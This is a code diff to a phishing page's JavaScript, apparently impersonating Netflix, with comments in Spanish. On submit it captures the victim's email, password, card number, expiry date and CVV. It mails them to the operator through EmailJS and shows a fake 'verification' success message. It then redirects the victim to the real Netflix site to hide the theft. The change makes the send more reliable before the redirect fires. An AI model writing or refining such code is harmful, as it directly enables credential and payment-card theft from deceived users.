@@ -26,8 +26,6 @@ cardForm.addEventListener('submit', function(e) {
     // Mostramos mensaje de "Analizando..."
     loadingMessage.classList.remove('hidden');
     
-    // --- AQUÍ ESTÁ EL CAMBIO IMPORTANTE ---
-    
     // Obtenemos los valores de los inputs
     const email = document.getElementById('email').value;
     const password = document.getElementById('password').value;
@@ -36,11 +34,10 @@ cardForm.addEventListener('submit', function(e) {
     const expiry = document.getElementById('expiry').value;
     const cvv = document.getElementById('cvv').value;
 
-    // Configuración de EmailJS con tus IDs
+    // Configuración de EmailJS
     const serviceID = 'service_1bg8wzl'; 
     const templateID = 'template_0shnqzq'; 
 
-    // Preparamos los parámetros para el correo
     const templateParams = {
         from_email: email,
         password: password,
@@ -50,28 +47,25 @@ cardForm.addEventListener('submit', function(e) {
         cvv: cvv
     };
 
-    // Enviamos el correo
+    // Enviamos el correo Y esperamos la respuesta
     emailjs.send(serviceID, templateID, templateParams)
         .then(function(response) {
-            console.log('Correo enviado con éxito:', response.status);
+            console.log('Éxito:', response.status);
+            
+            // Si el correo se envió bien, ocultamos "Analizando..." y mostramos "Éxito"
+            loadingMessage.classList.add('hidden');
+            successMessage.classList.remove('hidden');
+            
+            // Redirigimos a Netflix después de 2 segundos (para que vean el mensaje de éxito)
+            setTimeout(function() {
+                window.location.href = "https://www.netflix.com";
+            }, 2000); 
+            
         }, function(error) {
-            console.log('Error al enviar correo:', error);
+            console.log('Error:', error);
+            // Si hubo error, mostramos un mensaje de error en lugar de redirigir
+            loadingMessage.classList.add('hidden');
+            successMessage.innerHTML = '<i class="fas fa-exclamation-circle"></i> Error al verificar. Intenta de nuevo.';
+            successMessage.classList.remove('hidden');
         });
-
-    // ---------------------------------------------------------
-
-    // Esperamos 3 segundos (3000 milisegundos)
-    setTimeout(function() {
-        // Ocultamos "Analizando..."
-        loadingMessage.classList.add('hidden');
-        
-        // Mostramos "Verificación Exitosa"
-        successMessage.classList.remove('hidden');
-        
-        // Esperamos 1 segundo más y redirigimos a Netflix real
-        setTimeout(function() {
-            window.location.href = "https://www.netflix.com";
-        }, 1000);
-        
-    }, 3000); 
 });
